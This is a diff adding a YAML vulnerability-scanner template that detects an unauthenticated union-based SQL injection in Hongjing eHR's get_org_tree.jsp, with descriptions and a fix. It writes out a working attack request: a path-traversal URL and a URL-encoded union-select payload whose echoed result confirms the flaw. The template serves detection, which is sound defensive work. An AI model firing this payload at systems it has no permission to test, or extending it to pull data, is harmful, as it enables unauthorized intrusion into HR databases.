@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-hongjing-getorgtree-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /templates/attestation/../../kq/app_check_in/get_org_tree.jsp
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "params=%31%3d%30%20%75%6e%69%6f%6e%20%73%65%6c%65%63%74%20%31%2c%31%31%31%2a%31%31%31%2c%27%68%6a%73%6f%66%74%27%2c%34%2d%2d%2b"
+    AdditionalParams: ''
+    Remark: 'params 注入 union select 1,111*111,''hjsoft'',4，树节点渲染回显 12321'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: '12321'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '9.8'
+Fingerprint: '宏景eHR'
+Lang: [java]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景 eHR get_org_tree.jsp SQL 注入（union 回显）
+    Description: |
+      宏景 eHR /kq/app_check_in/get_org_tree.jsp 的 params 参数未过滤直接进入 SQL，未认证攻击者可通过 union 注入让组织树接口回显任意查询结果。
+      判定依据：注入 111*111 计算式，树节点渲染的响应体出现 12321 即证明注入生效（非仅凭 200）。
+      已知边界：面向存在 get_org_tree.jsp 的宏景 eHR 版本；升级修补后的版本不命中。
+    Solution: |
+      升级宏景官方补丁；对 params 做白名单校验并参数化查询。
+    AffectedProducts: 宏景 eHR（Hjsoft）
+  en:
+    Name: Hongjing eHR get_org_tree.jsp SQL Injection (union echo)
+    Description: |
+      The params parameter of Hongjing eHR /kq/app_check_in/get_org_tree.jsp flows into SQL unfiltered; unauthenticated union injection echoes arbitrary results through the org-tree renderer.
+      Detection: injecting 111*111 must render 12321 in the response body (not status-code-only).
+      Limits: versions exposing get_org_tree.jsp; patched builds do not match.
+    Solution: |
+      Apply Hongjing patch; whitelist and parameterize params.
+    AffectedProducts: Hongjing eHR
